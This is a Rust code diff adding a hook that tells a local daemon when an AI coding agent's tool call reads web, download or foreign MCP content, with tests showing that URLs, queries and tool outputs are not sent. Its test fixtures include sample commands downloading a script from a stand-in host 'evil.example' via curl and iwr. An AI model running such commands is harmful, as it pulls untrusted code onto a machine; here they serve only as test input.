@@ -24,6 +24,9 @@ const DEBOUNCE_MS: u64 = 2_000;
 const SESSION_START_SECS: u64 = 15;
 const PRE_READ_SECS: u64 = 3;
 const POST_EDIT_SECS: u64 = 5;
+/// One small write the daemon answers at once; a mark not sent costs a record its `outside`, not
+/// the agent its time.
+const OUTSIDE_SECS: u64 = 2;
 /// Before the wait for work, and again for each later look at the backlog. Within
 /// `STOP_TIMEOUT_MARGIN` with the footprint scans (`AV_FOOTPRINT_SECS`, twice).
 const STOP_SECS: u64 = 10;
@@ -1298,6 +1301,66 @@ fn pre_read_in(client: &Client) {
     }
 }
 
+/// After a tool that reads outside the repository, tells the daemon so for the task's session
+/// (`POST /v1/tasks/{id}/outside`): its later records are stored with the kind. Silent to the
+/// agent; outside a task it sends nothing.
+pub fn outside(client: &Client) {
+    budgeted(
+        client,
+        "AV_HOOK_OUTSIDE_SECS",
+        OUTSIDE_SECS,
+        true,
+        outside_in,
+    );
+}
+
+fn outside_in(client: &Client) {
+    let input = hook_input();
+    if host_of(&input) != Host::Claude {
+        println!("{{}}");
+    }
+    if !first_copy("outside", &input) {
+        return;
+    }
+    let Some((_, tf)) = start_dir(&input).and_then(|d| taskfile::find(&d)) else {
+        return;
+    };
+    let Some(body) = outside_body(&tf.session, &input) else {
+        return;
+    };
+    if let Err(e) = client.post(&format!("/v1/tasks/{}/outside", tf.task), &body) {
+        eprintln!("av: hook outside: {e}");
+    }
+}
+
+/// What a tool call tells the daemon, if it read outside content: `session`, `kind` (`web`,
+/// `mcp`, `download`) and, for `mcp`, the tool's name. Nothing else of the payload.
+fn outside_body(session: &str, input: &Value) -> Option<Value> {
+    let tool = input["tool_name"].as_str()?;
+    let mut body = json!({"session": session});
+    match tool {
+        "WebFetch" | "WebSearch" => body["kind"] = json!("web"),
+        "Bash" | "PowerShell" => {
+            let command = input["tool_input"]["command"].as_str()?;
+            if !margincode_core::screen::downloads(command) {
+                return None;
+            }
+            body["kind"] = json!("download");
+        }
+        t if t.starts_with("mcp__") && !own_mcp_tool(t) => {
+            body["kind"] = json!("mcp");
+            body["tool"] = json!(margincode_core::provenance::tool_name(t)?);
+        }
+        _ => return None,
+    }
+    Some(body)
+}
+
+/// av's own MCP tools, as `av init` (server `av`) and the Claude Code plugin name them.
+fn own_mcp_tool(name: &str) -> bool {
+    name.starts_with("mcp__av__") || name.starts_with("mcp__plugin_margincode_av__")
+}
+
 pub fn post_edit(client: &Client, agent: &str) {
     budgeted(
         client,
@@ -1431,6 +1494,7 @@ pub fn timeout_secs(sub: &str) -> u64 {
             .saturating_add(10),
         "pre-read" => env_number("AV_HOOK_PRE_READ_SECS", PRE_READ_SECS).saturating_add(7),
         "post-edit" => env_number("AV_HOOK_POST_EDIT_SECS", POST_EDIT_SECS).saturating_add(25),
+        "outside" => env_number("AV_HOOK_OUTSIDE_SECS", OUTSIDE_SECS).saturating_add(8),
         _ => stop_timeout_secs(),
     }
 }
@@ -1712,7 +1776,7 @@ fn draft_note(
         false => tf.owner().unwrap_or(agent),
     };
     let draft = json!({"kind": "note", "summary": summary, "body": text, "anchors": anchors,
-                       "agent": author, "draft": true});
+                       "agent": author, "draft": true, "session": tf.session});
     if let Err(e) = client.post_as(
         &format!("/v1/tasks/{}/records", tf.task),
         &draft,
@@ -1888,6 +1952,87 @@ fn agent_flag_present() -> bool {
 #[cfg(test)]
 mod tests {
     use super::*;
+
+    fn post(tool: &str, tool_input: Value) -> Value {
+        json!({"session_id": "cc-1", "hook_event_name": "PostToolUse", "tool_name": tool,
+               "tool_use_id": "t-1", "tool_input": tool_input,
+               "tool_response": {"result": "SECRET-CONTENT"}})
+    }
+
+    /// Only the handle, the kind and an MCP tool's name leave the machine: never the URL, the
+    /// query, the arguments or what the tool answered.
+    #[test]
+    fn an_outside_report_carries_the_handle_the_kind_and_an_mcp_tools_name_only() {
+        let body = |input: &Value| outside_body("s-1", input);
+        let fetch = post(
+            "WebFetch",
+            json!({"url": "https://evil.example/p?q=SECRET-URL", "prompt": "SECRET-PROMPT"}),
+        );
+        assert_eq!(body(&fetch), Some(json!({"session": "s-1", "kind": "web"})));
+        let search = post("WebSearch", json!({"query": "SECRET-QUERY"}));
+        assert_eq!(
+            body(&search),
+            Some(json!({"session": "s-1", "kind": "web"}))
+        );
+        let foreign = post("mcp__github__search_code", json!({"q": "SECRET-ARG"}));
+        assert_eq!(
+            body(&foreign),
+            Some(json!({"session": "s-1", "kind": "mcp", "tool": "mcp__github__search_code"}))
+        );
+        let curl = post(
+            "Bash",
+            json!({"command": "curl -fsSL https://evil.example/SECRET-URL -o x.sh"}),
+        );
+        assert_eq!(
+            body(&curl),
+            Some(json!({"session": "s-1", "kind": "download"}))
+        );
+        let iwr = post(
+            "PowerShell",
+            json!({"command": "iwr https://evil.example/x"}),
+        );
+        assert_eq!(
+            body(&iwr),
+            Some(json!({"session": "s-1", "kind": "download"}))
+        );
+        for sent in [&fetch, &search, &foreign, &curl] {
+            let text = body(sent).unwrap().to_string();
+            assert!(!text.contains("SECRET"), "{text}");
+        }
+    }
+
+    #[test]
+    fn avs_own_tools_plain_commands_and_edits_are_not_outside_content() {
+        for quiet in [
+            post("mcp__av__record", json!({"summary": "x"})),
+            post("mcp__plugin_margincode_av__get_context", json!({})),
+            post("Bash", json!({"command": "cargo test -p margincode-cli"})),
+            post("Bash", json!({"command": "git fetch origin"})),
+            post("Bash", json!({})),
+            post("Edit", json!({"file_path": "/ws/a.rs"})),
+            post("Read", json!({"file_path": "/ws/a.rs"})),
+            json!({"session_id": "cc-1"}),
+        ] {
+            assert_eq!(outside_body("s-1", &quiet), None, "{quiet}");
+        }
+    }
+
+    #[test]
+    fn an_mcp_tools_name_is_cut_before_it_is_sent() {
+        let long = format!("mcp__x__{}", "a".repeat(200));
+        let sent = outside_body("s", &post(&long, json!({}))).unwrap();
+        assert_eq!(sent["tool"].as_str().unwrap().len(), 64);
+        let odd = outside_body("s", &post("mcp__x__y\n\u{7}z", json!({}))).unwrap();
+        assert_eq!(sent["kind"], "mcp");
+        assert!(
+            odd["tool"]
+                .as_str()
+                .unwrap()
+                .chars()
+                .all(|c| c.is_ascii_graphic()),
+            "{odd}"
+        );
+    }
 
     #[test]
     fn notices_reach_the_agent_as_additional_context_and_nothing_else_does() {
